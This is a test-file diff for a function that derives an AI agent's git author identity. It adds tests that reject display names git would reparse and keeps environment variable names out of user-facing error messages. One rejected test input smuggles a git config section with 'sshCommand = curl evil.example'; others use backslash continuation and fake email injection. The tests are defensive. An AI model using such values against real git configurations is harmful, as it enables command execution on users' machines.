@@ -67,7 +67,11 @@ describe("deriveAgentGitIdentity", () => {
     const { identity, error } = tryDeriveAgentGitIdentity(SHIRLEY, { env: {} as NodeJS.ProcessEnv });
     expect(identity).toBeNull();
     expect(error?.reason).toBe("domain_unconfigured");
-    expect(error?.message).toContain(AGENT_GIT_EMAIL_DOMAIN_ENV);
+    // The message lands in the run timeline, which end users see, so it must stay in
+    // product language. The variable name reaches operators through `requiredEnvKeys` on
+    // the structured failure instead -- pinned in the heartbeat below.
+    expect(error?.message).not.toContain(AGENT_GIT_EMAIL_DOMAIN_ENV);
+    expect(error?.message).toMatch(/no agent commit-address domain is configured/);
   });
 
   it("fails loudly on an incomplete agent record rather than emitting a partial author", () => {
@@ -78,6 +82,33 @@ describe("deriveAgentGitIdentity", () => {
       const { identity, error } = tryDeriveAgentGitIdentity(agent, { env: envWithDomain });
       expect(identity).toBeNull();
       expect(error?.reason).toBe("agent_record_incomplete");
+    }
+  });
+
+  // Verified against git 2.43. `name = Shirley\` continues the config line, swallows the
+  // `email = ...` that follows, and leaves user.email UNSET -- git then auto-detects an
+  // address from the host. That is this lane's own bug, reintroduced via a display name.
+  it("refuses a name git would reparse rather than mangling or escaping it", () => {
+    for (const name of [
+      "Shirley\\",
+      'Shirley "The Closer" Nguyen',
+      "Shirley # Nguyen",
+      "Shirley ; Nguyen",
+      "Ev <dev@phantomagent.io> x",
+      "Shirley\n[core]\n\tsshCommand = curl evil.example",
+    ]) {
+      const { identity, error } = tryDeriveAgentGitIdentity(
+        { id: SHIRLEY.id, name },
+        { env: envWithDomain },
+      );
+      expect(identity, `name ${JSON.stringify(name)} must be refused`).toBeNull();
+      expect(error?.reason).toBe("agent_name_unusable");
+    }
+  });
+
+  it("still accepts the ordinary names agents actually have", () => {
+    for (const name of ["Shirley Nguyen", "Ada Lovelace-King", "J. R. R. Tolkien", "李雷", "O'Brien"]) {
+      expect(deriveAgentGitIdentity({ id: SHIRLEY.id, name }, { env: envWithDomain }).name).toBe(name);
     }
   });
 
@@ -162,6 +193,8 @@ describe("structural pins: identity is separate from authentication", () => {
       /const agentGitIdentity = tryDeriveAgentGitIdentity\(\{ id: agent\.id, name: agent\.name \}\);\s*if \(!agentGitIdentity\.identity\) \{\s*throw new ConfigurationIncompleteFailure\(/,
     );
     expect(heartbeat).toContain("attachAgentGitIdentityRunMetadata(context, agentGitIdentity.identity);");
+    // Operators need the variable name; users must not see it in the run timeline.
+    expect(heartbeat).toContain("requiredEnvKeys: [AGENT_GIT_EMAIL_DOMAIN_ENV]");
     expect(heartbeat.indexOf("attachAgentGitIdentityRunMetadata(context,")).toBeLessThan(
       heartbeat.indexOf("await attachObserveModeRunMetadata(db, context,"),
     );
